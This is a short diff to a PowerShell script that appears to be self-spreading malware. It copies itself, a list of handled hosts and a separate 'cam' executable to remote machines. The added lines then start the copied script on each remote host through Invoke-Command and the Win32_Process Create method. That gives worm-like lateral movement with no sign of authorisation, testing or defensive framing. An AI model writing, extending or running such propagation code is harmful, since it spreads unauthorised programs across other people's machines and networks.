@@ -180,6 +180,15 @@ try {
             fileTransfer $session $handledHostListPath "handledHosts.txt"
             fileTransfer $session $camPath $camExeName
 
+            # run self copy on the remote machine
+            $runResult = Invoke-Command -Session $session -ScriptBlock { 
+                $localFolder = "C:\rep_dir_$env:COMPUTERNAME"
+                $exePath = Join-Path -Path $localFolder -ChildPath $using:name
+                Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+                    CommandLine = $exePath
+                } -ErrorAction Stop 
+            } -ErrorAction Stop
+
             Write-Host "Successfully handled $machine."
         } catch {
             Write-Error "Failed to handle ${machine}: $_" -ErrorAction Continue
@@ -217,6 +226,8 @@ try {
                 fileTransfer $session $selfPath $name
                 fileTransfer $session $handledHostListPath "handledHosts.txt"
                 fileTransfer $session $camPath $camExeName
+
+                
                 
                 $failedHosts = $failedHosts | Where-Object { $_ -ne $machine }
                 Write-Host "Successfully handled $machine."
